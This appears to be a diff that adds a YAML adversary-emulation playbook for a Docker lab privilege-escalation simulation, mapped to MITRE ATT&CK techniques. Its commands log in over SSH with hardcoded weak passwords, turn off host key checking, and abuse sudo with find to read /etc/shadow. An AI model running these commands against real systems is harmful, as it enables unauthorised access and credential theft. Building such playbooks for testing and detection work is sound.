@@ -1,0 +1,20 @@
+# Mock Playbook: 권한 상승 시나리오
+scenario: "Privilege Escalation Simulation"
+tests:
+  - technique: "T1110"
+    executor: "bash"
+    command: "sshpass -p 'password123' ssh -o StrictHostKeyChecking=no victim@10.10.0.3 'id'"
+    target: "attacker"
+    execution_mode: "docker"
+
+  - technique: "T1548"
+    executor: "bash"
+    command: "sshpass -p 'password123' ssh -o StrictHostKeyChecking=no victim@10.10.0.3 'sudo find /etc/shadow -exec cat {} \\;'"
+    target: "attacker"
+    execution_mode: "docker"
+
+  - technique: "T1078"
+    executor: "bash"
+    command: "sshpass -p 'toor' ssh -o StrictHostKeyChecking=no root@10.10.0.3 'whoami'"
+    target: "attacker"
+    execution_mode: "docker"
